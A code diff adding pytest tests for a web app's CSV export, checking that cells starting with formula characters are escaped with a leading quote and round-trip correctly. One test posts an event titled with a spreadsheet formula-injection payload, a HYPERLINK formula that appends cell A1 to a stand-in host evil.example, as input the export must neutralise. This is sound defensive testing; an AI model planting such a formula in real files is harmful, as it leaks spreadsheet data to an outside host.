@@ -3,6 +3,53 @@
 import csv
 import io
 
+import pytest
+
+from app.services.csv_export import escape_cell, unescape_cell
+
+
+@pytest.mark.parametrize(
+    ("text", "cell"),
+    [
+        ("=1+1", "'=1+1"),
+        ("+61 400 000 000", "'+61 400 000 000"),
+        ("-2 days", "'-2 days"),
+        ("@home", "'@home"),
+        ("\t=1+1", "'\t=1+1"),
+        ("\r=1+1", "'\r=1+1"),
+        ("\n=1+1", "'\n=1+1"),
+        ("\uff1d1+1", "'\uff1d1+1"),  # full-width =
+        ("'Twas", "''Twas"),
+        ("Lunch = rest", "Lunch = rest"),
+        ("", ""),
+    ],
+)
+def test_escape_cell_round_trips(text: str, cell: str) -> None:
+    assert escape_cell(text) == cell
+    assert unescape_cell(cell) == text
+
+
+def test_export_escapes_text_cells_but_not_numbers(auth_client) -> None:
+    tag_ids = [
+        auth_client.post("/tags", json={"name": name}).json()["id"] for name in ("@home", "Family")
+    ]
+    auth_client.post(
+        "/events",
+        json={
+            "title": '=HYPERLINK("https://evil.example/?"&A1)',
+            "description": "+61 400 000 000",
+            "start_at": "2026-01-05T09:00:00+00:00",
+            "end_at": "2026-01-05T10:00:00+00:00",
+            "costs": [{"resource_key": "energy", "estimated_amount": "-2"}],
+            "tag_ids": tag_ids,
+        },
+    )
+    row = next(csv.DictReader(io.StringIO(auth_client.get("/events/export.csv").text)))
+    assert row["title"] == '\'=HYPERLINK("https://evil.example/?"&A1)'
+    assert row["description"] == "'+61 400 000 000"
+    assert row["tags"] == "'@home;Family"
+    assert row["energy_estimated"] == "-2.00"  # numbers are never escaped
+
 
 def test_export_requires_auth(client) -> None:
     assert client.get("/events/export.csv").status_code == 401
